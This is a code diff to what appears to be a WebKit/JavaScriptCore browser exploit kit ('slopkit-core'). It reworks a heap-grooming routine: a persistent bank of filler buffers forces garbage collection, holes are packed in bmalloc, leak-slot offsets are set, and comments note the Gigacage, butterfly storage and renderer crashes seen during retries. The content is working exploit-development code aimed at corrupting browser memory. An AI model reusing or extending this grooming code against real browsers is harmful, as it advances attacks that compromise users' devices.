@@ -250,7 +250,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-18";
+const REVISION = "slopkit-core-19";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -1833,6 +1833,22 @@ function loadHistoryCritical() {
   }
 }
 
+// run59: drains are the bulk filler that pushes the JavaScriptCore heap into a
+// collection; they have to stay alive for the whole page, so they live in their
+// own bank rather than in keepAlive (which is dropped on every retry).
+let drainBank = null;
+
+function ensureDrainBank() {
+  if (drainBank !== null) return;
+  drainBank = new Array(DRAIN_COUNT);
+  for (let i = 0; i < DRAIN_COUNT; ++i) drainBank[i] = buffer(DRAIN_SIZE);
+  emit(
+    "DRAIN-BANK",
+    `n=${DRAIN_COUNT}-bytes=${DRAIN_COUNT * DRAIN_SIZE}` +
+      `-total=${((DRAIN_COUNT * DRAIN_SIZE) / 1048576).toFixed(1)}MB`,
+  );
+}
+
 function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
@@ -1843,8 +1859,12 @@ function runGroomAndLoad() {
     // Freed by zeroing .length first so butterfly returns to cage before GC.
     // Kick arrays (doubles) also in JSValue Gigacage — same pool fills → forces GC.
 
-    for (let i = 0; i < DRAIN_COUNT; ++i)
-      keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
+    // run59: the drain bank is built once per page, not once per attempt.
+    // With the dev preset (n=512) that is 8 MB; rebuilding it every attempt is
+    // what made the renderer die around attempt 3 with no give-up line. The
+    // bank is kept alive for the page, which is what the old code did anyway
+    // (it pushed every buffer into keepAlive), only without the churn.
+    ensureDrainBank();
 
     // Allocate holes in sequential order: they pack contiguously in bmalloc.
     const holes = [
